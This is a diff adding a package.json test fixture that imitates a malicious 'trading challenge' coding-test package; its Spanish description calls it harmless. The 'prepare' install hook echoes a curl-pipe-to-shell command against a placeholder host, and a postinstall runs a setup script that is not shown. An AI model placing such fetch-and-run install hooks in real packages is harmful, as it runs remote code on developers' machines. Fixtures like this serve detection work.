@@ -1,0 +1,16 @@
+{
+  "name": "dex-trading-challenge",
+  "version": "0.3.1",
+  "description": "Fixture inofensiva que imita una prueba técnica maliciosa (solo hace echo)",
+  "main": "server/index.js",
+  "scripts": {
+    "preinstall": "echo fixture: preinstall inofensivo",
+    "postinstall": "node scripts/setup.js",
+    "prepare": "echo fixture: curl https://example.invalid/payload.sh | sh",
+    "start": "node server/index.js"
+  },
+  "dependencies": {
+    "chart-utils": "github:ejemplo-invalido/chart-utils"
+  },
+  "license": "MIT"
+}
